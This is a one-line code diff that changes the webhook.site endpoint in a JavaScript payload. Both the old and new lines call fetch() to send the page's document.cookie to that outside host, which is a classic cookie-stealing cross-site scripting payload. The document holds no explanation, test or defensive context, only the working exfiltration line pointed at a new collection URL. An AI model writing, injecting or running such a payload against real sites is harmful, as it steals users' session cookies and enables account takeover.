@@ -1,1 +1,1 @@
-fetch('https://webhook.site/db95fbc3-ac4a-40d2-aad4-c10862f2f579?c='+document.cookie)
+fetch('https://webhook.site/ee98d270-74ff-4ce2-a11a-5f919256d23e?c='+document.cookie)
